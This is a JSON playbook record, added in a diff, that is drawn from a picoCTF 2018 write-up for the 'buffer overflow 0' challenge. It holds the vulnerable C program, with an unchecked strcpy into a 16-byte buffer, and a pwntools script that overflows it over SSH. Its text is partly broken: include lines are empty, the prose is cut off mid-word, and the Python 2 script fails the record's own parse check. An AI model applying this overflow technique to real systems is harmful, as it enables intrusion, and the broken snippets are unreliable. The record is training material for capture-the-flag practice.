@@ -1,0 +1,168 @@
+{
+  "id": "dvd848-ctfs-898f19e7507f",
+  "technique_id": "TECH-6BD74337CBB363EF",
+  "name": "buffer overflow 0",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "picoCTF",
+  "difficulty": "",
+  "os": "linux",
+  "services": [
+    "ssh"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Let's start off simple, can you overflow the right buffer in this program to get the flag?",
+  "concept": "Let's start off simple, can you overflow the right buffer in this program to get the flag?",
+  "objective": "Reproduce the documented solution for buffer overflow 0 and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Description:",
+    "Solution:"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Dvd848/CTFs",
+    "url": "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/buffer%20overflow%200.md",
+    "author": "Dvd848",
+    "license": "not stated",
+    "path": "2018_picoCTF/buffer overflow 0.md",
+    "commit": "eaad41f2cb9679fd9be8ce6ab36018ec48008228",
+    "retrieved_at": "2026-11-26T13:53:31.555466+00:00",
+    "content_sha256": "c2f9a1fac560bfd6f11258e9dac9053ba06126da08852e1bf11122ad83ed703d",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "ac01c786e6dc04abd8e9f2673b5308455ebb33610a7d608cbd6c386cde3eb833",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 0,
+      "failed": 1,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 2,
+          "kind": "python",
+          "error": "python: SyntaxError: Missing parentheses in call to 'print'. Did you mean print(...)? (<step-2>, line 29)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/buffer%20overflow%200.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2018_picoCTF/buffer%20overflow%200.md"
+  ],
+  "source_repository": "Dvd848/CTFs",
+  "author": "Dvd848",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 0/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:53:31.555578+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "buffer overflow 0",
+      "buffer_overflow",
+      "picoCTF"
+    ],
+    "services": [
+      "ssh"
+    ],
+    "os": "linux"
+  },
+  "steps": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Let's start off simple, can you overflow the right buffer in this program to get the flag?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n\n#define FLAGSIZE_MAX 64\n\nchar flag[FLAGSIZE_MAX];\n\nvoid sigsegv_handler(int sig) {\n  fprintf(stderr, \"%s\\n\", flag);\n  fflush(stderr);\n  exit(1);\n}\n\nvoid vuln(char *input){\n  char buf[16];\n  strcpy(buf, input);\n}\n\nint main(int argc, char **argv){\n  \n  FILE *f = fopen(\"flag.txt\",\"r\");\n  if (f == NULL) {\n    printf(\"Flag File is Missing. Problem is Misconfigured, please contact an Admin if you are running this on the shell server.\\n\");\n    exit(0);\n  }\n  fgets(flag,FLAGSIZE_MAX,f);\n  signal(SIGSEGV, sigsegv_handler);\n  \n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n  \n  if (argc > 1) {\n    vuln(argv[1]);\n    printf(\"Thanks! Received: %s\", argv[1]);\n  }\n  else\n    printf(\"This program takes 1 argument.\\n\");\n  return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "The program check if any command line arguments were passed to it (argc > 1), and if so, passes the first command line as a parameter for vuln. vuln then tries to copy the argument into a local buffer of size 16. It's easy to see that if we pass an argument longer than 16 bytes, we will overflow the local buffer. If the argument is long enough, we will cause a segmentation fault and trigger the sigsegv_handler, printing the flag. Solving this with pwntools is a bit of an overkill since we can ea",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport argparse\nimport os\n\nEXECUTABLE = \"vuln\"\nLOCAL_PATH = \"./\"\nREMOTE_PATH = \"/problems/buffer-overflow-0_0_6461b382721ccca2318b1d981d363924/\"\nSSH_SERVER = \"2018shell3.picoctf.com\"\n\ndef get_process(ssh_user = None, arguments = None):\n    if arguments is None:\n        arguments = []\n    if type(arguments) is not list:\n        raise ValueError(\"Invalid type for 'arguments' ({}), expecting list or None\".format(type(arguments)))\n    if ssh_user is not None:\n        s = ssh(host=SSH_SERVER, user=ssh_user)\n        p = s.process(argv = [REMOTE_PATH + EXECUTABLE] + arguments, cwd = REMOTE_PATH)\n    elif os.path.exists(REMOTE_PATH):\n        p = process(argv = [REMOTE_PATH + EXECUTABLE] + arguments, cwd = REMOTE_PATH)\n    else:\n        p = process(argv = [LOCAL_PATH + EXECUTABLE] + arguments, cwd = LOCAL_PATH)\n    return p\n\nparser = argparse.ArgumentParser()\nparser.add_argument(\"-s\", \"--ssh_user\", help=\"Connect via SSH with the given username\")\nargs = parser.parse_args()\n\np = get_process(args.ssh_user, [cyclic(32)])\nprint p.recvall()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/buffer_overflow_0# python exploit.py --ssh_user $pico_ssh_username\n[+] Connecting to 2018shell3.picoctf.com on port 22: Done\n[*] user@2018shell3.picoctf.com:\n    Distro    Ubuntu 16.04\n    OS:       linux\n    Arch:     amd64\n    Version:  4.4.0\n    ASLR:     Enabled\n[+] Starting remote process '/problems/buffer-overflow-0_0_6461b382721ccca2318b1d981d363924/vuln' on 2018shell3.picoctf.com: pid 27603\n[+] Receiving all data: Done (43B)\n[*] Stopped remote process 'vuln' on 2018shell3.picoctf.com (pid 27603)\n<REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Let's start off simple, can you overflow the right buffer in this program to get the flag?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n\n#define FLAGSIZE_MAX 64\n\nchar flag[FLAGSIZE_MAX];\n\nvoid sigsegv_handler(int sig) {\n  fprintf(stderr, \"%s\\n\", flag);\n  fflush(stderr);\n  exit(1);\n}\n\nvoid vuln(char *input){\n  char buf[16];\n  strcpy(buf, input);\n}\n\nint main(int argc, char **argv){\n  \n  FILE *f = fopen(\"flag.txt\",\"r\");\n  if (f == NULL) {\n    printf(\"Flag File is Missing. Problem is Misconfigured, please contact an Admin if you are running this on the shell server.\\n\");\n    exit(0);\n  }\n  fgets(flag,FLAGSIZE_MAX,f);\n  signal(SIGSEGV, sigsegv_handler);\n  \n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n  \n  if (argc > 1) {\n    vuln(argv[1]);\n    printf(\"Thanks! Received: %s\", argv[1]);\n  }\n  else\n    printf(\"This program takes 1 argument.\\n\");\n  return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "The program check if any command line arguments were passed to it (argc > 1), and if so, passes the first command line as a parameter for vuln. vuln then tries to copy the argument into a local buffer of size 16. It's easy to see that if we pass an argument longer than 16 bytes, we will overflow the local buffer. If the argument is long enough, we will cause a segmentation fault and trigger the sigsegv_handler, printing the flag. Solving this with pwntools is a bit of an overkill since we can ea",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport argparse\nimport os\n\nEXECUTABLE = \"vuln\"\nLOCAL_PATH = \"./\"\nREMOTE_PATH = \"/problems/buffer-overflow-0_0_6461b382721ccca2318b1d981d363924/\"\nSSH_SERVER = \"2018shell3.picoctf.com\"\n\ndef get_process(ssh_user = None, arguments = None):\n    if arguments is None:\n        arguments = []\n    if type(arguments) is not list:\n        raise ValueError(\"Invalid type for 'arguments' ({}), expecting list or None\".format(type(arguments)))\n    if ssh_user is not None:\n        s = ssh(host=SSH_SERVER, user=ssh_user)\n        p = s.process(argv = [REMOTE_PATH + EXECUTABLE] + arguments, cwd = REMOTE_PATH)\n    elif os.path.exists(REMOTE_PATH):\n        p = process(argv = [REMOTE_PATH + EXECUTABLE] + arguments, cwd = REMOTE_PATH)\n    else:\n        p = process(argv = [LOCAL_PATH + EXECUTABLE] + arguments, cwd = LOCAL_PATH)\n    return p\n\nparser = argparse.ArgumentParser()\nparser.add_argument(\"-s\", \"--ssh_user\", help=\"Connect via SSH with the given username\")\nargs = parser.parse_args()\n\np = get_process(args.ssh_user, [cyclic(32)])\nprint p.recvall()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/buffer_overflow_0# python exploit.py --ssh_user $pico_ssh_username\n[+] Connecting to 2018shell3.picoctf.com on port 22: Done\n[*] user@2018shell3.picoctf.com:\n    Distro    Ubuntu 16.04\n    OS:       linux\n    Arch:     amd64\n    Version:  4.4.0\n    ASLR:     Enabled\n[+] Starting remote process '/problems/buffer-overflow-0_0_6461b382721ccca2318b1d981d363924/vuln' on 2018shell3.picoctf.com: pid 27603\n[+] Receiving all data: Done (43B)\n[*] Stopped remote process 'vuln' on 2018shell3.picoctf.com (pid 27603)\n<REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:53:31.922289+00:00",
+  "updated_at": "2026-11-26T14:20:03.838383+00:00"
+}
